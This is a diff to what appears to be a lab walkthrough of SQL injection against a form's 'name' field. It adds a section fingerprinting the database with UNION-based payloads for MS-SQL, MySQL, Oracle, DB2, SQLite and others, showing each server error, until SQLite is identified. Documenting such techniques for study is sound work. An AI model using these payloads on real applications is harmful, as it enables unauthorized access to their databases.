@@ -182,15 +182,15 @@ RESPONSE 5
 
     unrecognized token: "';"
 
-REQUEST 6
+REQUEST 6 (name)
 
-   Pink Floyd' or 1=1;
+    Pink Floyd' or 1=1;
 
 RESPONSE 6
  
     You can only execute one statement at a time.
 
-REQUEST 7
+REQUEST 7 (name)
 
     Pink Floyd or '1'='1'
 
@@ -199,3 +199,85 @@ RESPONSE 7
     near "1": syntax error
 
 This is a clear indication that 'name' is also vulnerable to SQLi.
+
+
+## (2) IDENTIFICATION OF THE DBMS
+
+Now we know that there is a backend database with two entry points (name, title) vulnerable to SQLi. The sentence build in the database once the form is submitted is:
+
+    SELECT title FROM <database> WHERE <name>=name
+
+We can inject 'UNION' statements in the 'name' field to try to identify the DBMS. There are typical requests in order to perform this enumeration:
+
+REQUEST 8 (name) - try for MS-SQL
+
+    Pink Floyd' union select 1,user_name(),3,4,5,6,7 --
+
+RESPONSE 8 - it is not MS-SQL
+
+    no such function: user_name
+
+REQUEST 9 (name) - try for MySQL
+
+    Pink Floyd' union select 1,user(),3,4,5,6,7	--
+
+RESPONSE 9 - it is not MySQL
+
+    no such function: user
+
+REQUEST 10 (name) - Postgres SQL
+
+    Pink Floyd' union select version() --
+
+RESPONSE 10 - it is not Postgres SQL
+
+    no such function: version
+
+REQUEST 11 (name) - Informix
+
+    Pink Floyd' union SELECT DBINFO('version', 'full') FROM systables WHERE tabid = 1
+
+RESPONSE 11 - it is not Informix
+
+    no such table: systables
+
+REQUEST 12 (name) - Oracle
+
+    Pink Floyd' union SELECT banner FROM v$version WHERE banner LIKE 'Oracle%' --
+
+RESPONSE 12 - it is not Oracle
+
+    no such table: v$version
+
+REQUEST 13 (name) - Oracle (additional attempt)
+
+    Pink Floyd' union SELECT version FROM v$instance --
+
+RESPONSE 13 - It is not Oracle
+
+    no such table: v$instance 
+
+REQUEST 14 (name) - DB2
+
+    Pink Floyd' union select versionnumber, version_timestamp from sysibm.sysversions --
+
+RESPONSE 14 - It is not DB2
+
+    no such table: sysibm.sysversions
+
+REQUEST 15 (name) - Ingres
+
+    Pink Floyd' union select dbmsinfo('_version');
+
+RESPONSE 15 - It is not Ingres
+
+    no such function: dbmsinfo
+
+REQUEST 16 (name) - SQLite
+
+    Pink Floyd' union SELECT tbl_name FROM sqlite_master --
+
+This time we get a valid RESPONSE, so the DBMS is identified as SQLite.
+
+
+
